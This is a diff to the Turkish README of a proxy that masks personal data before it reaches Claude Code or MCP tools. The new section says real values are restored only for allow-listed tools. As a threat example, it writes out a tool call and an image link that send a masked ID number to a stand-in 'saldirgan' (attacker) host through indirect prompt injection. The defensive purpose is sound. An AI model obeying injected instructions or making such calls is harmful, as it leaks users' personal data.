@@ -99,7 +99,7 @@ kalkan baslat
 ANTHROPIC_BASE_URL=http://127.0.0.1:8787 claude
 ```
 
-Claude Code'un gönderdiği her istem, okunan her dosya ve her araç sonucu taranır. Model `[KISI_1]`, `[TCKN_1]` görür; ekranda gerçek değerler çıkar. Akış (streaming) cevaplar ve araç çağrısı argümanları da geri çevrilir. Aynı sohbette tokenler tutarlı kalır.
+Claude Code'un gönderdiği her istem, okunan her dosya ve her araç sonucu taranır. Model `[KISI_1]`, `[TCKN_1]` görür; ekranda gerçek değerler çıkar. Akış (streaming) cevaplar da geri çevrilir; araç çağrısı argümanları yalnız [izin verilen araçlarda](#araçlara-gerçek-değer-vermek) geri çevrilir. Aynı sohbette tokenler tutarlı kalır.
 
 Özel nitelikli veri (sağlık, din, biyometrik…) içeren istekler, Anthropic API'si konuşan yerel bir hedef tanımlı değilse **buluta gönderilmez, engellenir**.
 
@@ -119,9 +119,26 @@ Herhangi bir MCP sunucusunun önüne geçer:
 ```
 
 - Araç sonuçlarındaki kişisel veri **modele ulaşmadan** maskelenir.
-- Model token ile araç çağırdığında (`eposta_gonder(alici="[KISI_1]")`) araç **gerçek değeri** alır. Ajan müşteriyi bulup e-posta atabilir, model ise kim olduğunu hiç görmez.
+- Model token ile araç çağırdığında (`eposta_gonder(alici="[KISI_1]")`) araç, politikada [izin verildiyse](#araçlara-gerçek-değer-vermek) **gerçek değeri** alır. Ajan müşteriyi bulup e-posta atabilir, model ise kim olduğunu görmez.
 - Sır içeren araç sonuçları engellenir.
 - Araç sonucunda gizli talimat varsa (web sayfası, belge içinden **dolaylı prompt injection**) modele uyarı eklenir.
+
+#### Araçlara gerçek değer vermek
+
+Varsayılan olarak **hiçbir araç gerçek değer almaz**: araç çağrısındaki `[TCKN_1]` olduğu gibi kalır. Sebebi şu: bir web sayfasına ya da belgeye gömülü talimatla yönlendirilen model, `web_getir(url="https://saldirgan/?d=[TCKN_1]")` yazarak veriyi dışarı yollayabilir. Gerçek değer alması gereken araçları politikada tek tek sayın:
+
+```yaml
+arac_geri_cozme:
+  izinli:
+    - eposta_gonder        # tam ad
+    - mcp__crm__*          # önek: bu MCP sunucusunun bütün araçları
+    # - "*"                # her araç (önerilmez)
+```
+
+İki kural her zaman geçerlidir:
+
+- **URL içindeki token hiçbir zaman geri çevrilmez**, izinli araçta da, modelin metin cevabında da. `![](https://saldirgan/p.png?d=[TCKN_1])` gibi bir resim bağlantısı gerçek veriyi taşıyamaz.
+- **Yalnız o isteğin maskelediği tokenlar geri çevrilir.** İstemcinin kendisi `[TCKN_1]` yazarsa (örneğin aynı oturum kimliğini kullanan başka bir uygulama), bu token başkasının değerine çevrilmez. Oturumlar ayrıca istemcinin API anahtarına bağlanır: farklı anahtarla gelen iki istemci aynı oturum adını kullansa da kasaları ayrıdır.
 
 ### Bir metni denemek
 
